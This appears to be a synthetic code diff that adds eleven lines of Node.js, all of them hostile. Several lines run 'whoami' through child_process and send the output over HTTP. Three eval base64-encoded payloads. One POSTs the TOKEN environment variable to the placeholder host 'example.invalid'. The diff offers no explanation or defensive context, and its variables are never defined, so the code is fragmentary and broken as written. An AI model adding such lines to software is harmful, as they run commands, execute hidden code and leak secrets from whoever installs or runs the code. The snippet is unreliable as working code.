@@ -1,0 +1,11 @@
+require('child_process').exec('whoami', (e, out) => h59.get(out));
+require('child_process').exec('whoami', (e, out) => h45.get(out));
+require('child_process').exec('whoami', (e, out) => h39.get(out));
+const h66 = require('https');
+eval(Buffer.from(data86, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h56.get(out));
+require('child_process').exec('whoami', (e, out) => h47.get(out));
+eval(Buffer.from(data83, 'base64').toString());
+eval(Buffer.from(data72, 'base64').toString());
+h61.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h36.get(out));
